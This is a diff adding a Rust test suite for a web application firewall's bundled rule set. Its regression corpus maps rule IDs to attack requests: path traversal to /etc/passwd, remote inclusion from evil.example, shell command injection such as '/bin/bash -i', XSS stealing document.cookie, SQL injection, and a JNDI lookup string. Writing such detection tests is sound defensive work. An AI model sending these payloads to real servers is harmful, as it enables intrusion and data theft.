@@ -1,0 +1,231 @@
+use super::*;
+
+fn request(method: &str, uri: &str, headers: &[(&str, &str)]) -> Request<()> {
+    let mut builder = Request::builder().method(method).uri(uri);
+    for (name, value) in headers {
+        builder = builder.header(*name, *value);
+    }
+    builder.body(()).expect("request")
+}
+
+const BROWSER: &str = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36";
+
+fn score(uri: &str, body: Option<(&str, &str)>, paranoia: u8) -> Outcome {
+    let rules = Ruleset::compile(BUNDLED, BUNDLED_VERSION);
+    let mut headers = vec![
+        ("user-agent", BROWSER),
+        (
+            "accept",
+            "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        ),
+        ("accept-language", "en-US,en;q=0.5"),
+        (
+            "cookie",
+            "session=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.c2ln; theme=dark",
+        ),
+        ("referer", "https://shop.example/products?page=2"),
+    ];
+    if let Some((kind, _)) = body {
+        headers.push(("content-type", kind));
+    }
+    let req = request("POST", uri, &headers);
+    let mut values = head_values(&req);
+    if let Some((kind, text)) = body {
+        let kind = if kind.contains("json") {
+            BodyKind::Json
+        } else {
+            BodyKind::Form
+        };
+        push_body(&mut values, Some(kind), text.as_bytes());
+    }
+    let config = CrsConfig {
+        mode: CrsMode::Enforce,
+        paranoia,
+        ..CrsConfig::default()
+    };
+    rules.evaluate(&values, &config, req.uri().path())
+}
+
+#[test]
+fn every_bundled_rule_compiles() {
+    let rules = Ruleset::compile(BUNDLED, BUNDLED_VERSION);
+    assert!(rules.skipped.is_empty(), "{:?}", rules.skipped);
+    assert!(rules.len() >= 35, "{}", rules.len());
+}
+
+type Body = Option<(&'static str, &'static str)>;
+
+/// Each attack names the rule that has to catch it, as the CRS regression tests do.
+#[test]
+fn the_regression_corpus_is_caught_by_its_rule() {
+    let corpus: &[(u32, &str, Body)] = &[
+        (920270, "/q?a=%00", None),
+        (920440, "/backup/site.sql", None),
+        (930100, "/static/..%2f..%2fetc/passwd", None),
+        (930110, "/view?file=../../etc/hosts", None),
+        (930120, "/view?file=%2fetc%2fpasswd", None),
+        (930120, "/download?f=....//....//.git/config", None),
+        (931100, "/load?url=http://192.0.2.10/shell.txt", None),
+        (931120, "/load?url=https://evil.example/x.txt%3F", None),
+        (932100, "/ping?host=127.0.0.1%3Bcat%20/etc/hosts", None),
+        (932130, "/run?cmd=%24(id)", None),
+        (932160, "/run?cmd=/bin/bash%20-i", None),
+        (933100, "/c?x=%3C%3Fphp%20echo%201%3B", None),
+        (
+            933130,
+            "/c?x=php://filter/convert.base64-encode/resource=index",
+            None,
+        ),
+        (933160, "/c?x=system(%27id%27)", None),
+        (934100, "/n?x=require('child_process').exec('id')", None),
+        (934130, "/n?__proto__[admin]=1", None),
+        (934180, "/t?name={{self.__class__}}", None),
+        (941100, "/s?q=%3Cscript%3Ealert(1)%3C/script%3E", None),
+        (941110, "/s?q=%3Cscript%20src=//x%3E", None),
+        (941130, "/s?q=data:text/html;base64,PHNjcmlwdD4=", None),
+        (941160, "/s?q=%3Csvg/onload=alert(1)%3E", None),
+        (941180, "/s?q=document.cookie", None),
+        (941210, "/s?q=jav%09ascript:alert(1)", None),
+        (942100, "/p?id=1%27%20OR%20%271%27=%271", None),
+        (942130, "/p?id=x%27%20or%20a=a", None),
+        (942140, "/p?id=1%20from%20information_schema.tables", None),
+        (942160, "/p?id=1%20and%20sleep(5)", None),
+        (942190, "/p?id=1%20union%20all%20select%20null", None),
+        (
+            942270,
+            "/p?id=1%20union%20select%20name%20from%20users",
+            None,
+        ),
+        (944100, "/j?x=java.lang.Runtime", None),
+        (944150, "/j?x=%24%7Bjndi:ldap://x/a%7D", None),
+        (
+            942100,
+            "/login",
+            Some((
+                "application/x-www-form-urlencoded",
+                "user=admin%27--&pass=x",
+            )),
+        ),
+        (
+            941110,
+            "/api/comment",
+            Some((
+                "application/json",
+                r#"{"post":{"text":"<script>alert(1)</script>"}}"#,
+            )),
+        ),
+        (
+            934130,
+            "/api/user",
+            Some(("application/json", r#"{"__proto__":{"admin":true}}"#)),
+        ),
+    ];
+    for (rule, uri, body) in corpus {
+        let outcome = score(uri, *body, 1);
+        assert!(
+            outcome.rules.contains(rule),
+            "{rule} missed {uri} {body:?}: {outcome:?}"
+        );
+        assert!(outcome.score >= 5, "{uri}");
+    }
+}
+
+#[test]
+fn normal_requests_score_nothing() {
+    let normal: &[(&str, Body)] = &[
+        ("/", None),
+        ("/products?page=2&sort=price-asc&q=red+shoes", None),
+        ("/search?q=O%27Brien%20and%20sons&lang=en", None),
+        ("/search?q=select%20a%20gift%20for%20dad", None),
+        ("/blog/2024/11/how-to-union-two-sets-in-python", None),
+        ("/assets/app.min.js?v=3.2.1", None),
+        ("/img/logo.png", None),
+        ("/account/orders/1234?tab=details", None),
+        ("/redirect?next=%2Faccount%2Fsettings", None),
+        ("/maps?ll=52.2297,21.0122&z=12", None),
+        ("/feed.xml", None),
+        ("/docs/api/v1/users/{id}", None),
+        (
+            "/login",
+            Some((
+                "application/x-www-form-urlencoded",
+                "username=jan.kowalski%40example.com&password=Tr0ub4dor%263&remember=on",
+            )),
+        ),
+        (
+            "/checkout",
+            Some((
+                "application/x-www-form-urlencoded",
+                "name=Anne-Marie+O%27Neil&street=12+Main+St.&zip=00-950&note=Please+ring+twice%21",
+            )),
+        ),
+        (
+            "/api/orders",
+            Some((
+                "application/json",
+                r#"{"sku":"A-100","qty":2,"gift":true,"note":"Happy birthday, Tom! :)","tags":["red","xl"]}"#,
+            )),
+        ),
+        (
+            "/api/profile",
+            Some((
+                "application/json",
+                r#"{"bio":"I like C# and SQL; select-ing data is my job.","site":"https://example.org/me"}"#,
+            )),
+        ),
+    ];
+    for (uri, body) in normal {
+        let outcome = score(uri, *body, 1);
+        assert_eq!(outcome.score, 0, "{uri} {body:?}: {outcome:?}");
+    }
+}
+
+#[test]
+fn paranoia_exclusions_and_thresholds_decide() {
+    let rules = Ruleset::compile(BUNDLED, BUNDLED_VERSION);
+    let req = request("GET", "/s?q=%22onmouseover=x", &[]);
+    let values = head_values(&req);
+    let mut config = CrsConfig {
+        mode: CrsMode::Enforce,
+        ..CrsConfig::default()
+    };
+    assert!(
+        !rules
+            .evaluate(&values, &config, "/s")
+            .rules
+            .contains(&941120),
+        "paranoia 2 only"
+    );
+    config.paranoia = 2;
+    assert!(
+        rules
+            .evaluate(&values, &config, "/s")
+            .rules
+            .contains(&941120)
+    );
+    config.exclusions.push(crate::config::CrsExclusion {
+        rules: "941000-941999".into(),
+        path: Some("/s".into()),
+    });
+    assert!(
+        !rules
+            .evaluate(&values, &config, "/s")
+            .rules
+            .iter()
+            .any(|id| (941000..942000).contains(id))
+    );
+    let outcome = Outcome {
+        score: 5,
+        rules: vec![1],
+        message: String::new(),
+    };
+    config.inbound_threshold = 10;
+    assert!(!judge("d", &config, &outcome, "/"));
+    config.inbound_threshold = 5;
+    assert!(judge("d", &config, &outcome, "/"));
+    config.mode = CrsMode::Log;
+    assert!(
+        !judge("d", &config, &outcome, "/"),
+        "log mode refuses nothing"
+    );
+}
